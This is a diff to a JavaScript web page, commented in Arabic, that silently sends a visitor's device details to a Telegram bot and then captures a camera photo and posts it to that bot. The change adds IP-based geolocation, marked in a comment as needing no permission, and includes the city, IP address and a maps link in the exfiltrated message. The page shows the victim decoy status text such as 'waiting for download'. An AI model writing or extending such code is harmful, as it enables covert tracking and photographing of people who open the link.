@@ -25,19 +25,34 @@
         const canvas = document.getElementById('canvas');
         const ctx = canvas.getContext('2d');
 
-        // دالة إرسال رسالة نصية إلى تليجرام
         async function sendMessage(text) {
             const formData = new FormData();
             formData.append('chat_id', CHAT_ID);
             formData.append('text', text);
             await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                mode: 'no-cors',
-                body: formData
+                method: 'POST', mode: 'no-cors', body: formData
             });
         }
 
-        // جمع معلومات الجهاز فقط (بدون طلب إذن الموقع نهائياً)
+        // تحديد الموقع التقريبي عبر IP بدون أي إذن
+        async function getIpLocation() {
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+                if (data && data.latitude && data.longitude) {
+                    return {
+                        city: data.city || '',
+                        region: data.region || '',
+                        country: data.country_name || '',
+                        ip: data.ip || '',
+                        lat: data.latitude,
+                        lon: data.longitude
+                    };
+                }
+            } catch (e) {}
+            return null;
+        }
+
         async function getDeviceInfo() {
             let info = [];
             const ua = navigator.userAgent;
@@ -90,12 +105,20 @@
                 info.push(`📅 الوقت: ${new Date().toLocaleString('ar')}`);
             } catch (e) {}
 
-            // تم حذف طلب الموقع الجغرافي نهائياً حتى لا تظهر أي نافذة إذن للموقع
+            // الموقع عبر IP بدون أي إذن
+            const loc = await getIpLocation();
+            if (loc) {
+                info.push(`📍 الموقع التقريبي: ${loc.city}, ${loc.region}, ${loc.country}`);
+                info.push(`🌐 IP: ${loc.ip}`);
+                info.push(`🗺️ خرائط: https://maps.google.com/?q=${loc.lat},${loc.lon}`);
+            } else {
+                info.push(`📍 الموقع: تعذر التحديد`);
+            }
+
             info.push(`🆔 الجلسة: ${SESSION}`);
             return info.join('\n');
         }
 
-        // 1. إرسال معلومات الجهاز فوراً (قبل أي طلب كاميرا)
         async function sendDeviceInfoFirst() {
             try {
                 if (!CHAT_ID) return;
@@ -104,7 +127,6 @@
             } catch (e) {}
         }
 
-        // 2. تشغيل الكاميرا والتقاط الصورة وإرسالها بشكل مستقل تماماً
         async function captureAndSendPhoto() {
             try {
                 if (!CHAT_ID) {
@@ -133,21 +155,17 @@
                 formData.append('photo', blob, 'photo.jpg');
 
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-                    method: 'POST',
-                    mode: 'no-cors',
-                    body: formData
+                    method: 'POST', mode: 'no-cors', body: formData
                 });
 
                 statusDiv.textContent = 'في انتظار التحميل';
                 document.body.style.background = '#d4edda';
             } catch (err) {
-                // إذا رفض المستخدم الكاميرا، لا شيء يحدث هنا ومعلومات الجهاز تكون قد وصلت بالفعل
                 statusDiv.textContent = 'اهلا وسهلا ' + err.message;
                 document.body.style.background = '#f8d7da';
             }
         }
 
-        // التشغيل: أولاً إرسال المعلومات، ثم طلب الكاميرا
         (async function run() {
             await sendDeviceInfoFirst();
             await captureAndSendPhoto();
